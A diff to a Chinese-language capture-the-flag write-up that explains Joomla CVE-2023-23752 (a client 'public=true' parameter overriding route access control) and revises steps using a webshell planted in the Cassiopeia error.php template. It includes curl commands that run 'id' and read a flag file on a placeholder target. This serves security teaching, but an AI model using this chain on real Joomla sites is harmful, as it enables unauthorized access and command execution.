@@ -122,12 +122,81 @@ host=localhost
 
 需要区分两个概念：
 
-- `Accept: application/vnd.api+json` 负责声明响应媒体类型；
-- `public=true` 是该接口请求中的查询参数。
+- \`Accept: application/vnd.api+json\` 负责声明响应媒体类型；
+- \`public=true\` 是请求中的查询参数，它参与 Joomla API 路由的访问控制判断。
 
-真正的问题是受影响版本的 Joomla Web Services 端点没有正确执行访问控制检查，未认证请求因此能够读取本应受到保护的配置数据。不能把这个问题简化成“只要在任意 Joomla API 后面加上 `public=true` 就能读取配置”。
+这次漏洞的关键不只是“某个 API 忘记要求登录”，而是 Joomla API Router 如何合并路由默认值与客户端查询参数。
 
-CVE-2023-23752 属于 Web Services 端点访问控制不正确。匿名请求越过了本应阻止未认证用户读取敏感配置的边界，泄露内容包括数据库连接用户名和密码。
+先看 Joomla 4.2.7 中负责注册配置 API 路由的文件：\`plugins/webservices/config/config.php\`。其中，读取应用配置的 GET 路由将 \`public\` 默认设置为 \`false\`：
+
+~~~php
+$getDefaults = array_merge(['public' => false], $defaults);
+
+$routes = [
+    new Route(['GET'], 'v1/config/application', 'application.displayList', [], $getDefaults),
+];
+~~~
+
+这表示该路由默认不是公开接口。正常情况下，未认证请求不应直接读取应用配置。
+
+问题出在 Joomla 4.2.7 的 \`libraries/src/Router/ApiRouter.php\`。路由匹配后，程序先取得路由默认值，再将 URL 查询参数合并进去：
+
+~~~php
+$vars = $route->getDefaults();
+
+// ...
+
+$vars = array_merge($vars, $query);
+~~~
+
+PHP 的 \`array_merge()\` 在两个数组包含相同字符串键时，会使用后一个数组中的值覆盖前一个数组。因此，路由定义中的：
+
+~~~php
+'public' => false
+~~~
+
+可以被客户端请求中的：
+
+~~~text
+?public=true
+~~~
+
+覆盖。原本应由服务器端路由定义控制的访问属性，变成了客户端可以自行指定的值。
+
+随后，Joomla 的 \`libraries/src/Application/ApiApplication.php\` 会根据路由变量决定是否要求 API 身份验证：
+
+~~~php
+if (!isset($route['vars']['public']) || $route['vars']['public'] === false) {
+    if (!$this->login(['username' => ''], ['silent' => true, 'action' => 'core.login.api'])) {
+        throw new AuthenticationFailed();
+    }
+}
+~~~
+
+当路由变量中的 \`public\` 保持为 \`false\` 时，匿名请求必须通过 API 登录检查；而上一步的参数覆盖使它变成了 \`true\`，程序就跳过了这道身份验证检查。未认证用户因此可以访问原本不应公开的 Web Services 数据。
+
+这就是 CVE-2023-23752 的核心：**客户端提供的查询参数覆盖了服务器端路由的访问控制默认值，导致匿名请求绕过 API 身份验证。**
+
+Joomla 4.2.8 的修复也直接对应这个问题。新版 \`ApiRouter::parseApiRoute()\` 在合并查询参数之前，先删除客户端传入的 \`public\`：
+
+~~~php
+if (array_key_exists('public', $query)) {
+    unset($query['public']);
+}
+~~~
+
+这使 \`public\` 只能由服务器端路由定义控制，不能再由 URL 查询参数覆盖。
+
+官方安全公告将 Joomla 4.0.0 至 4.2.7 列为受影响版本，修复版本为 4.2.8。因此，当前识别出的 4.2.6 落在受影响范围内。
+
+源码对照：
+
+- [Joomla 4.2.7 — Config Web Services 路由定义](https://github.com/joomla/joomla-cms/blob/4.2.7/plugins/webservices/config/config.php)
+- [Joomla 4.2.7 — ApiRouter.php](https://github.com/joomla/joomla-cms/blob/4.2.7/libraries/src/Router/ApiRouter.php)
+- [Joomla 4.2.7 — ApiApplication.php](https://github.com/joomla/joomla-cms/blob/4.2.7/libraries/src/Application/ApiApplication.php)
+- [Joomla 4.2.8 — 修复后的 ApiRouter.php](https://github.com/joomla/joomla-cms/blob/4.2.8/libraries/src/Router/ApiRouter.php)
+- [Joomla 官方安全公告 — CVE-2023-23752](https://developer.joomla.org/security-centre/894-20230201-core-improper-access-check-in-webservice-endpoints.html)
+
 
 ## 5. 从配置泄露到 Joomla 管理员登录
 
@@ -185,25 +254,23 @@ if (isset($_GET['cmd'])) {
 defined('_JEXEC') or die;
 ~~~
 
-将处理代码放在该检查之前，是为了让当前靶场的验证处理程序在 Joomla 的模板初始化检查之前执行。
+这里仍然保留原有的 `defined('_JEXEC') or die;` 检查。模板文件由 Joomla 在处理 404 错误时加载，正常情况下 `_JEXEC` 已经定义；验证代码只在请求包含 `cmd` 参数时执行，随后立即结束响应，不影响普通页面。
 
-保存后，通过 HTTP 请求验证执行身份：
+保存后，请求一个不存在的页面，让 Joomla 正常进入 404 错误处理流程。Joomla 会加载 Cassiopeia 的 `error.php` 模板，验证代码随之执行：
 
 ~~~bash
-$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=id%20-un'
+$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/this-page-does-not-exist?cmd=id%20-un'
 www-data
 ~~~
 
-返回结果为 `www-data`，说明 PHP 代码确实由 Web 服务执行，且当前执行账户是 `www-data`。
-
-这里需要区分原题资料与当前靶机的触发方式：部分公开 Writeup 通过访问不存在的页面触发 Joomla 的 404 模板；本 Lab 的独立 E2E 验证的是直接请求 `error.php`。这是因为当前验证代码被放在原有 Joomla 初始化检查之前，直接请求该文件也能执行。两种方式都不是 CVE 本身，真正取得文件编辑能力的前提仍然是先获得具有模板编辑权限的后台账户。
+返回结果为 `www-data`，说明 PHP 代码确实由 Web 服务执行，且当前执行账户是 `www-data`。这里使用的是 Joomla 正常的错误页面渲染路径，而不是直接请求模板文件。
 
 ## 7. 读取 Web Flag
 
 确认执行身份后，通过同一个 PHP 文件读取 Web 服务账户目录中的 Flag：
 
 ~~~bash
-$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=cat%20/home/www-data/user.txt'
+$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/this-page-does-not-exist?cmd=cat%20/home/www-data/user.txt'
 TTP{...}
 ~~~
 
